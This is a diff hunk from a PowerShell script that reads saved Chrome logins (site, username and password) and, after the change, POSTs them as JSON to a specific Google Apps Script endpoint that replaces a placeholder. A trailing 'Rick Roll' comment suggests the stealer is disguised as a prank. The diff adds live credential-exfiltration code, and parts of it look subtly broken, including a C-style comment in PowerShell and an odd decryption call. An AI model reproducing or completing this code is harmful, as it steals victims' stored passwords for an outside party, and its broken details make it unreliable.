@@ -24,7 +24,7 @@ if(Test-Path $chrome) {
     $creds += @{url=$reader[0];user=$reader[1];pass=[System.Text.Encoding]::UTF8.GetString([System.Runtime.InteropServices.Marshal]::PtrToStructure($reader[2], [byte[]]))};
   }
   $conn.Close();
-  Invoke-WebRequest -Uri 'https://script.google.com/macros/s/YOUR_ID/exec' -Method POST -Body ($creds | ConvertTo-Json);
+  Invoke-WebRequest -Uri 'https://script.google.com/macros/s/AKfycbzX_Ds95yDvKUc05cIhFIqq20NIGe4nNzQuX7j1pRFwdJpvPi4laxNzyO9wJjaWmaAMMA/exec' -Method POST -Body ($creds | ConvertTo-Json);
 }
 
 // Rick Roll after 5 sec
